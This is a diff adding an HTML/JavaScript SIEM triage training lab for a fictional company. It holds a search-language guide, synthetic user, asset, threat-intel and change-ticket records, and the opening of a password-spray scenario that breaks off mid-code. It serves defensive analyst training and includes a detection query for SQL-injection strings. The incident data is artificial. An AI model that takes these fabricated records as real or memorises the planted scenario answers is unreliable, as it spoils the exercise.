@@ -1,0 +1,1111 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>NW-SIEM | SOC Incident Triage Lab</title>
+<style>
+:root{--bg:#0f1419;--bg2:#151c24;--bg3:#1c2530;--line:#2a3542;--tx:#d7dee6;--mu:#8593a3;--acc:#4fc08d;--acc2:#2aa1d4;--crit:#e0475b;--high:#f0883e;--med:#e3b341;--low:#58a6ff;--mono:Consolas,"SF Mono",Menlo,monospace}
+*{box-sizing:border-box}html,body{margin:0;height:100%}
+body{background:var(--bg);color:var(--tx);font:14px/1.45 "Segoe UI",system-ui,-apple-system,sans-serif;display:flex;flex-direction:column}
+a{color:var(--acc2);cursor:pointer}code{font-family:var(--mono);background:#0b1016;padding:1px 5px;border-radius:3px;color:#9fe0bf;font-size:12.5px}
+header{display:flex;align-items:center;gap:18px;padding:8px 16px;background:#0a0e13;border-bottom:2px solid var(--acc);flex-wrap:wrap}
+.logo{font-weight:700;font-size:17px;letter-spacing:.5px}.logo span{color:var(--acc)}.logo small{color:var(--mu);font-weight:400;margin-left:8px;font-size:12px}
+.hsp{flex:1}.hstat{color:var(--mu);font-size:13px}.hstat b{color:var(--acc);font-size:15px}
+.prog{width:140px;height:6px;background:var(--bg3);border-radius:3px;overflow:hidden}#hdr-bar{height:100%;background:var(--acc);transition:width .4s}
+#analyst{background:var(--bg3);border:1px solid var(--line);color:var(--tx);padding:5px 8px;border-radius:4px;width:170px}
+.btn{background:var(--acc);color:#06140d;border:0;padding:7px 14px;border-radius:4px;font-weight:600;cursor:pointer;font-size:13px}.btn:hover{filter:brightness(1.1)}
+.btn.ghost{background:transparent;color:var(--tx);border:1px solid var(--line)}.btn.ghost:hover{border-color:var(--acc)}.btn.sm{padding:3px 9px;font-weight:400}.btn.big{padding:10px 22px;font-size:15px}
+.wrap{flex:1;display:flex;min-height:0}
+aside{width:330px;min-width:330px;background:var(--bg2);border-right:1px solid var(--line);display:flex;flex-direction:column}
+.qh{padding:10px 12px;display:flex;justify-content:space-between;align-items:center;border-bottom:1px solid var(--line);font-weight:600}
+.qh select{background:var(--bg3);color:var(--tx);border:1px solid var(--line);padding:3px;border-radius:3px}
+#queue{overflow-y:auto;flex:1}
+.qitem{padding:10px 12px;border-bottom:1px solid var(--line);cursor:pointer;border-left:3px solid transparent}.qitem:hover{background:var(--bg3)}.qitem.active{background:var(--bg3);border-left-color:var(--acc)}
+.qtop{display:flex;gap:8px;align-items:center;font-size:12px}.qid{font-family:var(--mono);color:var(--mu)}.qtitle{margin:4px 0 2px;font-weight:500}.qmeta{color:var(--mu);font-size:12px}
+.sev{padding:1px 7px;border-radius:3px;font-size:11px;font-weight:700;text-transform:uppercase;color:#fff}.sev-crit{background:var(--crit)}.sev-high{background:var(--high)}.sev-med{background:var(--med);color:#222}.sev-low{background:var(--low);color:#071a2e}
+.st{margin-left:auto;font-size:11px;padding:1px 7px;border-radius:10px;border:1px solid var(--line);color:var(--mu)}.st-New{color:#58a6ff;border-color:#58a6ff}.st-InProgress{color:var(--med);border-color:var(--med)}.st-Closed{color:var(--acc);border-color:var(--acc)}
+.inchead .st{margin-left:6px}
+.diff{font-size:11px;color:var(--mu);border:1px dashed var(--line);padding:1px 6px;border-radius:3px;margin-left:4px}
+main{flex:1;overflow-y:auto;padding:16px 20px;min-width:0}
+.inchead h2{margin:6px 0 2px;font-size:20px}.incid{font-family:var(--mono);color:var(--mu);display:flex;align-items:center;gap:6px}.rule{color:var(--mu);font-size:13px}
+.tabs{display:flex;gap:2px;border-bottom:1px solid var(--line);margin:14px 0}.tab{background:none;border:0;color:var(--mu);padding:8px 16px;cursor:pointer;font-size:14px;border-bottom:2px solid transparent}.tab:hover{color:var(--tx)}.tab.on{color:var(--tx);border-bottom-color:var(--acc)}
+.panel{background:var(--bg2);border:1px solid var(--line);border-radius:6px;padding:14px 16px;margin-bottom:14px}
+.panel h3,.home h3{margin:14px 0 8px;font-size:14px;color:var(--acc);text-transform:uppercase;letter-spacing:.5px}.panel h3:first-child{margin-top:0}
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:14px}@media(max-width:1100px){.grid2{grid-template-columns:1fr}}
+.tbl{border-collapse:collapse;width:100%}.tbl th,.tbl td{border-bottom:1px solid var(--line);padding:5px 8px;text-align:left;vertical-align:top}.tbl th{color:var(--mu);font-weight:600;white-space:nowrap}
+.tbl.small{font-size:13px}.muted{color:var(--mu);font-weight:400;text-transform:none;letter-spacing:0}
+.wf{margin:0;padding-left:20px}.wf li{margin:3px 0}
+.idxlist{display:flex;flex-wrap:wrap;gap:6px}.idx{background:var(--bg3);border:1px solid var(--line);color:var(--tx);padding:5px 10px;border-radius:4px;cursor:pointer;font-family:var(--mono);font-size:12.5px}.idx:hover{border-color:var(--acc)}.idx span{color:var(--mu);margin-left:8px}
+.hint{background:#1a2a22;border-left:3px solid var(--acc);padding:7px 10px;margin:6px 0;font-family:var(--mono);font-size:12.5px;white-space:pre-wrap}
+.searchbar{display:flex;gap:8px;align-items:stretch}
+#q{flex:1;min-height:58px;background:#0b1016;color:#e6edf3;border:1px solid var(--line);border-radius:4px;padding:9px 10px;font:14px var(--mono);resize:vertical}#q:focus{outline:none;border-color:var(--acc)}
+.sbtns{display:flex;flex-direction:column;gap:6px}.tp{background:var(--bg3);color:var(--tx);border:1px solid var(--line);padding:5px;border-radius:4px;font-size:12px}
+.srow{display:flex;align-items:center;gap:8px;margin:8px 0;font-size:13px}#hist{flex:1;max-width:700px;background:var(--bg3);color:var(--tx);border:1px solid var(--line);padding:4px;border-radius:4px;font-family:var(--mono);font-size:12px}
+.rhead{display:flex;justify-content:space-between;align-items:center;padding:8px 0;border-bottom:1px solid var(--line)}
+.vtabs button{background:var(--bg3);border:1px solid var(--line);color:var(--mu);padding:4px 12px;cursor:pointer}.vtabs button.on{color:var(--tx);border-color:var(--acc)}
+.evwrap{display:flex;gap:12px;margin-top:8px}.fields{width:210px;min-width:210px;font-size:12.5px}
+.fh{color:var(--mu);font-weight:600;margin:8px 0 4px;text-transform:uppercase;font-size:11px}.fld{display:flex;justify-content:space-between;padding:2px 6px;cursor:pointer;border-radius:3px}.fld:hover{background:var(--bg3)}.fn{color:var(--acc2);overflow:hidden;text-overflow:ellipsis}.fc{color:var(--mu)}
+.fpop{background:#0b1016;border:1px solid var(--acc);border-radius:4px;padding:6px;margin:4px 0 8px}.fph{margin-bottom:4px}.fpl{font-size:12px;margin-bottom:4px}
+.fpv{display:flex;justify-content:space-between;gap:6px;padding:2px 4px;cursor:pointer;font-family:var(--mono);font-size:11.5px;word-break:break-all}.fpv:hover{background:var(--bg3)}.fpv i{color:var(--mu);font-style:normal}
+.evlist{flex:1;min-width:0}.ev{border-bottom:1px solid var(--line);padding:6px 4px}.ev:hover{background:#121920}
+.evt{display:flex;gap:10px;cursor:pointer}.car{color:var(--mu);width:10px}.evtime{font-family:var(--mono);font-size:12px;color:var(--mu);white-space:nowrap;min-width:135px}
+.raw{font-family:var(--mono);font-size:12.5px;word-break:break-all;white-space:pre-wrap}.raw .k{color:#79c0ff}.raw .v{color:#e6edf3}
+.evmeta{font-family:var(--mono);font-size:11.5px;color:var(--mu);padding-left:165px}.evmeta a{color:#a5d6ff}
+.evdetail{margin:6px 0 4px 165px}.fd td{font-family:var(--mono);font-size:12px;word-break:break-all}.fd .act{white-space:nowrap;width:50px}.fd .act a{font-weight:700;padding:0 3px;text-decoration:none}
+.tblwrap{overflow-x:auto;margin-top:8px}.tbl.res th{cursor:pointer;background:var(--bg3);position:sticky;top:0}.tbl.res td{font-family:var(--mono);font-size:12.5px;word-break:break-word;max-width:600px}.tbl.res tr:hover td{background:#121920}
+.pager{display:flex;gap:4px;justify-content:center;margin:12px 0;align-items:center}.pager button{background:var(--bg3);border:1px solid var(--line);color:var(--tx);padding:3px 9px;cursor:pointer;border-radius:3px}.pager button.on{border-color:var(--acc);color:var(--acc)}.pager button:disabled{opacity:.4}
+.err{background:#3a1820;border:1px solid var(--crit);padding:10px;border-radius:4px;margin-top:10px;font-family:var(--mono)}.empty{color:var(--mu);padding:20px;text-align:center}
+.tin{width:100%;min-height:80px;background:#0b1016;color:var(--tx);border:1px solid var(--line);border-radius:4px;padding:8px;font-family:var(--mono);font-size:12.5px;margin-bottom:8px}
+.tin1{width:100%;background:#0b1016;color:var(--tx);border:1px solid var(--line);border-radius:4px;padding:7px;font-family:var(--mono);margin:4px 0 8px}
+.tout{background:#0b1016;border:1px solid var(--line);padding:8px;min-height:30px;white-space:pre-wrap;word-break:break-all;font-size:12.5px;border-radius:4px}
+.notes{width:100%;min-height:420px;background:#0b1016;color:var(--tx);border:1px solid var(--line);border-radius:4px;padding:10px;font-family:var(--mono);font-size:13px}
+.verdicts{display:grid;grid-template-columns:repeat(3,1fr);gap:10px}.vopt{border:1px solid var(--line);border-radius:6px;padding:10px;cursor:pointer;display:flex;flex-direction:column;gap:4px}.vopt:has(input:checked){border-color:var(--acc);background:#13251c}.vopt span{color:var(--mu);font-size:12.5px}
+.qq{margin:10px 0 14px}.qqt{font-weight:600;margin-bottom:4px}.mco{display:block;padding:3px 0 3px 4px;cursor:pointer}.mco:hover{color:#fff}
+.submitrow{display:flex;gap:16px;align-items:center;margin-top:10px}
+.scorebox{display:flex;gap:20px;align-items:center;padding:14px;border-radius:6px;margin-bottom:6px}.scorebox.good{background:#13251c;border:1px solid var(--acc)}.scorebox.ok{background:#2a2412;border:1px solid var(--med)}.scorebox.bad{background:#2e161b;border:1px solid var(--crit)}
+.sbig{font-size:42px;font-weight:700}.sbig span{font-size:18px;color:var(--mu)}
+.ans{color:var(--acc)}.debrief{background:var(--bg3);padding:12px;border-radius:4px;line-height:1.6;white-space:pre-wrap}
+.home{max-width:980px}.home h2{margin-top:4px}.cards{display:flex;gap:10px;flex-wrap:wrap;margin:14px 0}.card{background:var(--bg2);border:1px solid var(--line);border-radius:6px;padding:10px 16px;text-align:center;min-width:100px;color:var(--mu)}
+.big{font-size:28px;font-weight:700;color:var(--tx)}.big.crit{color:var(--crit)}.big.high{color:var(--high)}.big.med{color:var(--med)}.big.low{color:var(--low)}
+#guide{position:fixed;inset:0;background:rgba(0,0,0,.65);display:none;align-items:center;justify-content:center;z-index:50}
+.gbox{background:var(--bg2);border:1px solid var(--line);border-radius:8px;max-width:900px;width:92%;max-height:88vh;overflow-y:auto;padding:18px 22px}
+.gbox h2{margin-top:0}.gbox pre{background:#0b1016;padding:8px 10px;border-radius:4px;font-family:var(--mono);font-size:12.5px;color:#9fe0bf;white-space:pre-wrap}
+#toast{position:fixed;bottom:20px;right:20px;background:var(--acc);color:#06140d;padding:8px 16px;border-radius:4px;opacity:0;transition:opacity .3s;font-weight:600}#toast.show{opacity:1}
+::-webkit-scrollbar{width:9px;height:9px}::-webkit-scrollbar-thumb{background:#2a3542;border-radius:5px}
+</style>
+</head>
+<body>
+<header>
+  <div class="logo">NW<span>-SIEM</span><small>Northwind Industries SOC · Incident Triage Lab</small></div>
+  <div class="hsp"></div>
+  <input id="analyst" placeholder="Analyst name">
+  <div class="hstat" id="hdr-score"></div>
+  <div class="hstat" id="hdr-prog"></div><div class="prog"><div id="hdr-bar"></div></div>
+  <button class="btn ghost sm" onclick="showGuide(true)">📖 Search Guide</button>
+  <button class="btn ghost sm" onclick="exportReport()">⬇ Export Report</button>
+  <button class="btn ghost sm" onclick="resetAll()">Reset Lab</button>
+  <button class="btn ghost sm" onclick="CUR=null;renderAll()">🏠</button>
+</header>
+<div class="wrap">
+  <aside><div class="qh">Incident Queue <select id="qfilter"><option>All</option><option>New</option><option>In Progress</option><option>Closed</option></select></div><div id="queue"></div></aside>
+  <main id="main"></main>
+</div>
+<div id="guide" onclick="if(event.target===this)showGuide(false)"><div class="gbox">
+<h2>Search Language Guide</h2>
+<p>NW-SIEM uses a Splunk SPL-style language: a <b>base search</b>, then <b>commands</b> chained with pipes <code>|</code>. Field names are case-insensitive. All data is pre-scoped to the selected incident's timeframe, plus shared reference indexes.</p>
+<h3>Base search</h3>
+<pre>index=proxy user=agarcia                 field equals value (AND is implicit)
+index=edr Image=*powershell.exe          * wildcard
+index=web status!=200                    not equal
+index=proxy bytes_out>1000000            numeric compare (&gt; &lt; &gt;= &lt;=)
+index=dns NOT query=*.microsoft.com      negate a term
+index=vpn user=jmartin OR user=agarcia   OR binds adjacent terms
+index=* 203.0.113.77                     free-text search across all raw events
+index=web "UNION SELECT"                 quoted phrase</pre>
+<h3>Commands</h3>
+<pre>| stats count by user, src_ip                    aggregate (count, dc, sum, avg, min, max, range, values, list, earliest, latest)
+| stats count dc(Service_Name) as spns by Account_Name
+| table _time user src_ip action                 choose columns (wildcards ok: | table src_*)
+| sort -count                                    sort descending (+field or field for ascending)
+| head 20   /  | tail 20                         limit results
+| top limit=5 dest_host     /   | rare user      most/least common values
+| dedup user                                     unique by field(s)
+| where count>5                                  filter results after stats
+| search action=failure                          filter mid-pipeline
+| rename count as attempts
+| eval mb=round(bytes_out/1048576,2)             arithmetic + round, lower, upper, len, abs
+| sort _time | delta _time as gap                seconds between consecutive events (beacon hunting!)
+| fields - _raw     /   | reverse</pre>
+<h3>Reference indexes (every incident)</h3>
+<pre>index=assets       CMDB: hostname, ip, role, owner, criticality
+index=identity     AD users: user, department, title, manager, primary_host
+index=threatintel  indicator, verdict, description, asn, first_seen
+index=itsm         ServiceNow changes/problems: number, short_description, start, end
+index=hr           Workday events: resignations, PTO, job changes</pre>
+<h3>UI tips</h3>
+<p>Click an event to expand its fields and use <b>＋ / －</b> to add or exclude a value. Click a field in the left sidebar to see its top values. Press <b>Enter</b> to search and <b>Shift+Enter</b> for a new line. Use <b>📌 Pin</b> to copy a search into your notes. The <b>Tools</b> tab has Base64/URL decoders and ATT&CK / Event ID cheat sheets.</p>
+<button class="btn" onclick="showGuide(false)">Close</button></div></div>
+<div id="toast"></div>
+<script>
+// ===================== LAB DATA =====================
+const TZ = '-05:00';
+function T(s) { return Date.parse(s.replace(' ', 'T') + TZ); }
+function rng(seed) { return function () { seed |= 0; seed = seed + 0x6D2B79F5 | 0; let t = Math.imul(seed ^ seed >>> 15, 1 | seed); t = t + Math.imul(t ^ t >>> 7, 61 | t) ^ t; return ((t ^ t >>> 14) >>> 0) / 4294967296; }; }
+const pick = (r, a) => a[Math.floor(r() * a.length)];
+const DOM = 'northwind-industries.example';
+function b64utf16(s) { let bin = ''; for (const ch of s) { const c = ch.charCodeAt(0); bin += String.fromCharCode(c & 255, c >> 8); } return btoa(bin); }
+
+// ---------- Global reference data ----------
+const IDENTITY = [
+  ['jmartin', 'Jordan Martin', 'Customer Operations', 'Billing Specialist', 'sthompson', 'WS-CUS-041', '10.10.12.41'],
+  ['agarcia', 'Ana Garcia', 'Finance - Accounts Payable', 'AP Specialist', 'pwilliams', 'WS-FIN-015', '10.10.13.15'],
+  ['rpatel', 'Ravi Patel', 'Engineering', 'Program Manager', 'cdavis', 'NW-LT-0391', '10.10.15.91'],
+  ['lchen', 'Lin Chen', 'Finance', 'Financial Analyst', 'pwilliams', 'WS-FIN-022', '10.10.13.22'],
+  ['dkowalski', 'Dana Kowalski', 'Finance - Pricing', 'Senior Pricing Analyst', 'pwilliams', 'WS-FIN-007', '10.10.13.7'],
+  ['tnguyen', 'Tuan Nguyen', 'Engineering - Controls', 'Controls Engineer', 'cdavis', 'WS-ENG-114', '10.10.14.114'],
+  ['bwhite', 'Brian White', 'IT Infrastructure', 'Systems Administrator', 'rsantos', 'WS-IT-201', '10.10.14.201'],
+  ['jdoe', 'Jamie Doe', 'IT Identity Services', 'Directory Services Admin', 'rsantos', 'PAW-JDOE01', '10.10.2.21'],
+  ['kobrien', "Kelly O'Brien", 'Customer Operations', 'Customer Service Rep', 'sthompson', 'WS-CUS-018', '10.10.12.18'],
+  ['hlee', 'Hannah Lee', 'Human Resources', 'HR Generalist', 'nkim', 'WS-HR-009', '10.10.16.9'],
+  ['mjohnson', 'Marcus Johnson', 'Field Operations', 'Field Ops Supervisor', 'cdavis', 'WS-OPS-033', '10.10.17.33'],
+  ['sthompson', 'Sarah Thompson', 'Customer Operations', 'Customer Ops Manager', 'nkim', 'WS-CUS-002', '10.10.12.2'],
+  ['emurphy', 'Erin Murphy', 'Marketing', 'Marketing Specialist', 'nkim', 'WS-MKT-033', '10.10.18.33'],
+  ['pwilliams', 'Paul Williams', 'Finance - Treasury', 'Treasury Manager', 'nkim', 'WS-FIN-030', '10.10.13.30'],
+  ['cdavis', 'Chris Davis', 'Engineering - SCADA', 'SCADA Engineer', 'nkim', 'WS-ENG-120', '10.10.14.120'],
+  ['nkim', 'Nora Kim', 'Legal', 'Associate General Counsel', 'nkim', 'WS-LEG-004', '10.10.19.4'],
+  ['rsantos', 'Rafael Santos', 'IT Infrastructure', 'Network Engineering Lead', 'nkim', 'WS-IT-210', '10.10.14.210'],
+].map(a => ({ user: a[0], name: a[1], dept: a[2], title: a[3], manager: a[4], host: a[5], ip: a[6] }));
+const ID = Object.fromEntries(IDENTITY.map(i => [i.user, i]));
+
+const ASSETS = [
+  ['NW-DC01', '10.10.1.10', 'Windows Server 2022', 'Domain Controller', 'IT Identity Services', 'critical', 'Tampa DC'],
+  ['NW-DC02', '10.10.1.11', 'Windows Server 2022', 'Domain Controller', 'IT Identity Services', 'critical', 'Phoenix DC'],
+  ['NW-SCCM01', '10.10.1.15', 'Windows Server 2019', 'Microsoft SCCM / MECM Primary Site', 'IT Endpoint Engineering', 'high', 'Tampa DC'],
+  ['NW-SQL01', '10.10.3.20', 'Windows Server 2019', 'SQL Server - Reporting (SSRS)', 'IT Data Platforms', 'high', 'Tampa DC'],
+  ['NW-VULNSCAN01', '10.10.5.50', 'RHEL 9', 'Tenable Nessus Vulnerability Scanner', 'Cyber - Vulnerability Management', 'high', 'Tampa DC'],
+  ['NW-FS-HR02', '10.10.30.12', 'Windows Server 2019', 'File Server - HR Shares', 'IT Infrastructure', 'high', 'Tampa DC'],
+  ['NW-FS-FIN01', '10.10.30.20', 'Windows Server 2019', 'File Server - Finance Shares', 'IT Infrastructure', 'high', 'Tampa DC'],
+  ['NW-WEB-PORTAL01', '10.20.0.25', 'Ubuntu 22.04 / nginx', 'Customer Billing Portal (DMZ)', 'Digital - Customer Apps', 'critical', 'DMZ'],
+  ['vpn-us-east', '10.200.0.1', 'PAN-OS', 'GlobalProtect VPN Gateway - US East', 'IT Network', 'high', 'Tampa DC'],
+  ['vpn-eu-fra', '10.210.0.1', 'PAN-OS', 'GlobalProtect VPN Gateway - Frankfurt', 'IT Network', 'high', 'Frankfurt DC'],
+  ['NW-EGRESS-ATL', '192.0.2.10', 'NAT', 'Corporate Internet Egress - Atlanta', 'IT Network', 'high', 'Atlanta'],
+  ['NW-EGRESS-FRA', '192.0.2.50', 'NAT', 'Corporate Internet Egress - Frankfurt (vpn-eu-fra NAT pool)', 'IT Network', 'high', 'Frankfurt'],
+  ['EWS-SCADA01', '10.50.1.10', 'Windows 10 LTSC', 'OT Engineering Workstation (authorized Modbus writes)', 'OT Engineering', 'critical', 'Plant 14 Control Room'],
+  ['HMI-PLT14', '10.50.1.20', 'Windows 10 LTSC', 'Plant 14 HMI (read-only polling)', 'OT Operations', 'critical', 'Plant 14 Control Room'],
+  ['RTU-PLT14', '10.50.2.10', 'RTU Firmware 4.2', 'Remote Terminal Unit - Plant 14', 'OT Operations', 'critical', 'Plant 14'],
+  ['NW-JUMP-OT01', '10.50.0.5', 'Windows Server 2019', 'OT Jump Host', 'OT Engineering', 'critical', 'Tampa DC'],
+  ['OT-SW-PLT14', '10.50.0.14', 'Cisco IOS', 'Plant 14 Access Switch', 'OT Network', 'critical', 'Plant 14 Control Room'],
+].map(a => ({ hostname: a[0], ip: a[1], os: a[2], role: a[3], owner: a[4], criticality: a[5], location: a[6] }));
+
+const GLOBAL_BASE = T('2026-11-20 09:00:00');
+function buildGlobal() {
+  const out = [];
+  IDENTITY.forEach((i, n) => out.push({ _time: GLOBAL_BASE + n * 1000, index: 'identity', sourcetype: 'ad:users', host: 'NW-DC01', user: i.user, full_name: i.name, email: i.user + '@' + DOM, department: i.dept, title: i.title, manager: i.manager, primary_host: i.host, primary_ip: i.ip, admin_account: (i.user === 'bwhite' ? 'bwhite_adm' : i.user === 'jdoe' ? 'jdoe_adm' : 'none'), office: (i.user === 'rpatel' ? 'Atlanta, GA (hybrid)' : 'Tampa, FL') }));
+  IDENTITY.forEach((i, n) => out.push({ _time: GLOBAL_BASE + 60000 + n * 1000, index: 'assets', sourcetype: 'cmdb:ci', host: 'cmdb', hostname: i.host, ip: i.ip, os: 'Windows 11 Enterprise', role: 'User Workstation', owner: i.user, criticality: 'medium', location: 'Tampa, FL' }));
+  ASSETS.forEach((a, n) => out.push(Object.assign({ _time: GLOBAL_BASE + 120000 + n * 1000, index: 'assets', sourcetype: 'cmdb:ci', host: 'cmdb' }, a)));
+  const ti = [
+    ['203.0.113.77', 'ip', 'malicious', 'Password spray / credential stuffing infrastructure', 'AS64500 BulletHost Ltd', 'RO', '2026-10-02'],
+    ['198.51.100.23', 'ip', 'suspicious', 'VPS hosting - observed AiTM phishing proxy', 'AS64511 CloudVPS BV', 'NL', '2026-11-19'],
+    ['192.0.2.50', 'ip', 'benign', 'OWNED: Northwind Industries corporate egress (Frankfurt)', 'AS64496 Northwind Industries', 'DE', '2019-03-01'],
+    ['192.0.2.10', 'ip', 'benign', 'OWNED: Northwind Industries corporate egress (Atlanta)', 'AS64496 Northwind Industries', 'US', '2019-03-01'],
+    ['micr0soft-helpdesk.com', 'domain', 'malicious', 'Credential phishing (typosquat of microsoft) - registered 2026-11-21', 'n/a', 'n/a', '2026-11-21'],
+    ['cdn-update-check.xyz', 'domain', 'suspicious', 'Newly registered domain (3 days) - no reputation', 'n/a', 'n/a', '2026-11-21'],
+    ['203.0.113.145', 'ip', 'suspicious', 'Hosting provider - newly observed, self-signed TLS cert', 'AS64502 FastHost', 'US', '2026-11-21'],
+    ['mega.nz', 'domain', 'benign', 'Online Storage / Personal cloud file sharing', 'n/a', 'NZ', '2013-01-19'],
+    ['198.51.100.88', 'ip', 'malicious', 'Web application attack source - sqlmap scanning reported', 'AS64512 ScanNet', 'US', '2026-11-10'],
+    ['cloudfront.net', 'domain', 'benign', 'Amazon CloudFront CDN (random subdomains are normal)', 'AS16509 Amazon', 'US', '2008-11-18'],
+    ['akamaihd.net', 'domain', 'benign', 'Akamai CDN (random subdomains are normal)', 'AS20940 Akamai', 'US', '2010-05-01'],
+    ['acme-supplies-portal.com', 'domain', 'suspicious', 'Lookalike of vendor acme-supplies.com - registered 2026-11-20', 'n/a', 'n/a', '2026-11-20'],
+  ];
+  ti.forEach((t, n) => out.push({ _time: GLOBAL_BASE + 180000 + n * 1000, index: 'threatintel', sourcetype: 'ti:indicator', host: 'tip', indicator: t[0], type: t[1], verdict: t[2], description: t[3], asn: t[4], country: t[5], first_seen: t[6] }));
+  const itsm = [
+    ['CHG0045821', 'Normal', 'Deploy software inventory PowerShell script via SCCM to "All Workstations - Tampa" collection', 'Implement', 'Approved', 'IT Endpoint Engineering', '2026-11-24 02:00', '2026-11-24 05:00', 'Script runs as SYSTEM via CcmExec, writes CSV to \\\\NW-SCCM01\\Inventory$'],
+    ['STD-0007', 'Standard', 'Weekly authenticated vulnerability scan of server & workstation subnets (Tenable Nessus from NW-VULNSCAN01)', 'Recurring', 'Pre-approved', 'Cyber - Vulnerability Management', 'Tuesdays 01:00', 'Tuesdays 05:00', 'Scanner IP 10.10.5.50, credential svc_nessus'],
+    ['CHG0046102', 'Normal', 'Create service account svc_sqlreport for SSRS. Add to group SQL-Report-Readers ONLY.', 'Scheduled', 'Approved', 'IT Data Platforms', '2026-11-26 18:00', '2026-11-26 20:00', 'Implementer: jdoe_adm. No privileged group membership authorized.'],
+    ['CHG0046230', 'Normal', 'RTU-PLT14 firmware maintenance (Modbus register map update)', 'Scheduled', 'Approved', 'OT Engineering', '2026-12-02 09:00', '2026-12-02 13:00', 'All writes from EWS-SCADA01 only, with control room notified'],
+    ['CHG0045990', 'Normal', 'Monthly OS patching NW-WEB-PORTAL01', 'Closed', 'Approved', 'Digital - Customer Apps', '2026-11-21 22:00', '2026-11-21 23:30', 'Completed successfully'],
+    ['CHG0046011', 'Normal', 'GlobalProtect portal config change - add Frankfurt gateway to gateway list', 'Closed', 'Approved', 'IT Network', '2026-11-22 20:00', '2026-11-22 21:00', 'Completed; see PRB0004410'],
+    ['PRB0004410', 'Problem', 'Known issue: GlobalProtect auto-selects vpn-eu-fra for some US users after CHG0046011', 'Open', 'n/a', 'IT Network', '2026-11-23 08:00', 'n/a', 'US users egress via Frankfurt (192.0.2.50). Fix scheduled 2026-11-25.'],
+  ];
+  itsm.forEach((c, n) => out.push({ _time: GLOBAL_BASE + 240000 + n * 1000, index: 'itsm', sourcetype: 'servicenow:change', host: 'servicenow', number: c[0], type: c[1], short_description: c[2], state: c[3], approval: c[4], assignment_group: c[5], start: c[6], end: c[7], notes: c[8] }));
+  const hr = [
+    ['dkowalski', 'Resignation Submitted', '2026-11-21', 'Last day 2026-12-04. Departing to undisclosed employer.'],
+    ['bwhite', 'PTO', '2026-11-20', 'Out of office 2026-11-20 through 2026-11-30 (travel, no laptop)'],
+    ['hlee', 'Job Change', '2026-10-01', 'Promoted to HR Generalist'],
+    ['emurphy', 'New Hire', '2026-09-08', 'Marketing Specialist onboarding complete'],
+    ['tnguyen', 'Training', '2026-11-03', 'Completed annual security awareness training'],
+    ['rpatel', 'Work Location', '2026-06-01', 'Hybrid - Atlanta home office'],
+  ];
+  hr.forEach((h, n) => out.push({ _time: T(h[2] + ' 09:00:00') + n, index: 'hr', sourcetype: 'workday:events', host: 'workday', user: h[0], event_type: h[1], effective_date: h[2], details: h[3] }));
+  return out;
+}
+
+// ---------- Background noise ----------
+const NORMAL_DOMAINS = ['login.microsoftonline.com', 'outlook.office365.com', 'www.google.com', 'teams.microsoft.com', 'www.bing.com', 'northwindindustries.sharepoint.com', 'www.linkedin.com', 'weather.com', 'northwind.service-now.com', 'www.cnn.com', 'update.googleapis.com', 'www.example.com'];
+function noise(seed, start, end, n, kinds) {
+  const r = rng(seed), out = [];
+  kinds = kinds || ['proxy', 'dns', 'auth', 'fw'];
+  for (let i = 0; i < n; i++) {
+    const t = start + Math.floor(r() * (end - start)), id = pick(r, IDENTITY), k = pick(r, kinds), d = pick(r, NORMAL_DOMAINS);
+    if (k === 'proxy') out.push({ _time: t, index: 'proxy', sourcetype: 'zscaler:web', host: 'zscaler', user: id.user, src_ip: id.ip, src_host: id.host, url: 'https://' + d + '/', dest_host: d, http_method: 'GET', status: 200, action: 'allowed', category: 'Business/Productivity', bytes_out: 400 + Math.floor(r() * 2000), bytes_in: 5000 + Math.floor(r() * 90000), user_agent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0' });
+    else if (k === 'dns') out.push({ _time: t, index: 'dns', sourcetype: 'ms:dns', host: 'NW-DC01', src_ip: id.ip, query: d, record_type: 'A', answer: '13.107.' + Math.floor(r() * 255) + '.' + Math.floor(r() * 255), reply_code: 'NOERROR' });
+    else if (k === 'auth') out.push({ _time: t, index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: 'NW-DC01', EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: id.user, Logon_Type: 3, Source_Network_Address: id.ip, Workstation_Name: id.host, Authentication_Package: 'Kerberos' });
+    else if (k === 'fw') out.push({ _time: t, index: 'firewall', sourcetype: 'pan:traffic', host: 'NW-FW01', src_ip: id.ip, dest_ip: '13.107.' + Math.floor(r() * 255) + '.' + Math.floor(r() * 255), dest_port: 443, protocol: 'tcp', action: 'allowed', rule: 'Outbound-Web', app: 'ssl' });
+    else if (k === 'svchost') out.push({ _time: t, index: 'edr', sourcetype: 'sysmon', host: pick(r, ['NW-FS-HR02', 'NW-FS-FIN01']), EventCode: 1, Image: 'C:\\Windows\\System32\\svchost.exe', CommandLine: 'C:\\Windows\\System32\\svchost.exe -k netsvcs -p', ParentImage: 'C:\\Windows\\System32\\services.exe', User: 'NT AUTHORITY\\SYSTEM', Signed: 'true', Signer: 'Microsoft Windows' });
+  }
+  return out;
+}
+
+// ---------- Scenarios ----------
+const SCENARIOS = [];
+
+// S1 Password spray + MFA fatigue
+SCENARIOS.push({
+  id: 'INC-26-1101', title: 'Excessive VPN Authentication Failures Followed by Success', rule: 'VPN - Multiple Failed Logins Followed by Successful Login', severity: 'High', difficulty: 'Beginner', time: T('2026-11-24 02:41:00'),
+  description: 'The correlation search detected >25 failed VPN authentications across multiple accounts from a single external source, followed by a successful VPN session within 60 minutes. Determine whether an account was compromised and what the attacker did next.',
+  entities: { 'Source IP': '203.0.113.77', 'Gateway': 'vpn-us-east', 'Accounts targeted': 'Multiple' },
+  events() {
+    const out = [], b = T('2026-11-24 02:10:00'), r = rng(11);
+    const targets = ['jmartin', 'agarcia', 'kobrien', 'hlee', 'mjohnson', 'sthompson', 'emurphy', 'pwilliams', 'lchen', 'nkim', 'rsantos', 'tnguyen', 'cdavis', 'dkowalski', 'administrator', 'admin', 'test', 'vpnuser'];
+    for (let round = 0; round < 3; round++) targets.forEach((u, i) => {
+      const t = b + round * 600000 + i * 2000 + Math.floor(r() * 900);
+      if (round === 2 && u === 'jmartin') out.push({ _time: t, index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-us-east', user: u, src_ip: '203.0.113.77', action: 'primary_auth_success', reason: 'password accepted - MFA challenge sent', gateway: 'vpn-us-east', client: 'GlobalProtect 6.2.1 Linux' });
